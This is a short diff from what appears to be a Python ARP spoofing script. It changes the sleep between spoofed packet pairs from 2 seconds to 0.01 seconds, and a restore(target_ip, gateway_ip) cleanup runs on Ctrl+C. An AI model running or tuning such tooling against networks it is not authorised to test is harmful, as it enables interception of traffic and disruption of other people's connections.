@@ -143,7 +143,7 @@ if __name__ == "__main__":
             packet_count += 2
             sys.stdout.write(f"\r[+] Packets Sent: {packet_count}")
             sys.stdout.flush()
-            time.sleep(2)
+            time.sleep(0.01)
     except KeyboardInterrupt:
         print("\n\n[!] Detected Ctrl+C. Cleaning up...")
         restore(target_ip, gateway_ip)
